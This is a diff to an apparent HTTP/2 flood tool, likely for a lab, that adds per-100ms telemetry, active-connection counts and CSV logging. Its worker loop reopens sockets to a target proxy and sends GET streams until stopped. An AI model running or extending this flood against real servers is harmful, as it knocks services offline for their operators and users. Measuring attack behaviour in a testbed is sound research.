@@ -48,6 +48,25 @@ async def open_h2_socket(host, port):
     return reader, writer, conn
 
 
+async def attack_sampler(args, stats, stop_event, csv_writer, csv_file):
+    # [RANDOM] 100ms periodic telemetry sampling for time-series attack RPS and concurrency plots
+    last_sent = 0
+    last_t = time.perf_counter()
+    while not stop_event.is_set():
+        await asyncio.sleep(0.1)
+        now_t = time.perf_counter()
+        dt = max(now_t - last_t, 1e-6)
+        cur_sent = stats["sent"]
+        rps = (cur_sent - last_sent) / dt
+        csv_writer.writerow([
+            now_ms(), -1, "SAMPLE", args.mode,
+            cur_sent, stats["reconnects"], stats["active_conns"], f"{rps:.2f}"
+        ])
+        csv_file.flush()
+        last_sent = cur_sent
+        last_t = now_t
+
+
 async def attack_worker(worker_id, args, stats, stop_event, csv_writer):
     req_headers = [
         (":method", "GET"),
@@ -62,10 +81,16 @@ async def attack_worker(worker_id, args, stats, stop_event, csv_writer):
             break
 
         reader = writer = conn = None
+        connected = False
         try:
             reader, writer, conn = await open_h2_socket(args.host, args.port)
+            connected = True
             stats["reconnects"] += 1
-            csv_writer.writerow([now_ms(), worker_id, "CONNECT", stats["sent"], stats["reconnects"]])
+            stats["active_conns"] += 1
+            csv_writer.writerow([
+                now_ms(), worker_id, "CONNECT", args.mode,
+                stats["sent"], stats["reconnects"], stats["active_conns"], "0.00"
+            ])
 
             while not stop_event.is_set():
                 if args.streams > 0 and stats["sent"] >= args.streams:
@@ -109,6 +134,12 @@ async def attack_worker(worker_id, args, stats, stop_event, csv_writer):
         except Exception:
             await asyncio.sleep(0.01)  # [RANDOM] 10ms backoff before reconnecting if proxy drops socket
         finally:
+            if connected:
+                stats["active_conns"] = max(0, stats["active_conns"] - 1)
+                csv_writer.writerow([
+                    now_ms(), worker_id, "DISCONNECT", args.mode,
+                    stats["sent"], stats["reconnects"], stats["active_conns"], "0.00"
+                ])
             if writer:
                 try:
                     writer.close()
@@ -118,15 +149,21 @@ async def attack_worker(worker_id, args, stats, stop_event, csv_writer):
 
 
 async def run_attack(args):
-    stats = {"sent": 0, "reconnects": 0}
+    stats = {"sent": 0, "reconnects": 0, "active_conns": 0}
     stop_event = asyncio.Event()
     start = time.perf_counter()
 
     csv_file = open("/home/ubuntu/attack_events.csv", "w", newline="")
     csv_writer = csv.writer(csv_file)
-    csv_writer.writerow(["timestamp_ms", "worker_id", "event", "sent_total", "reconnects"])
-    csv_writer.writerow([now_ms(), -1, "ATTACK_START", 0, 0])
+    csv_writer.writerow([
+        "timestamp_ms", "worker_id", "event", "mode",
+        "sent_total", "reconnects", "active_conns", "current_rps"
+    ])
+    csv_writer.writerow([now_ms(), -1, "ATTACK_START", args.mode, 0, 0, 0, "0.00"])
+    csv_file.flush()
 
+    sampler_task = asyncio.create_task(
+        attack_sampler(args, stats, stop_event, csv_writer, csv_file))
     workers = [
         asyncio.create_task(attack_worker(i, args, stats, stop_event, csv_writer))
         for i in range(args.connections)
@@ -137,10 +174,13 @@ async def run_attack(args):
         stop_event.set()
 
     await asyncio.gather(*workers, return_exceptions=True)
+    sampler_task.cancel()
     elapsed = max(time.perf_counter() - start, 1e-6)
     rps = stats["sent"] / elapsed
 
-    csv_writer.writerow([now_ms(), -1, "ATTACK_END", stats["sent"], stats["reconnects"]])
+    csv_writer.writerow([
+        now_ms(), -1, "ATTACK_END", args.mode,
+        stats["sent"], stats["reconnects"], stats["active_conns"], f"{rps:.2f}"])
     csv_file.flush()
     csv_file.close()
 
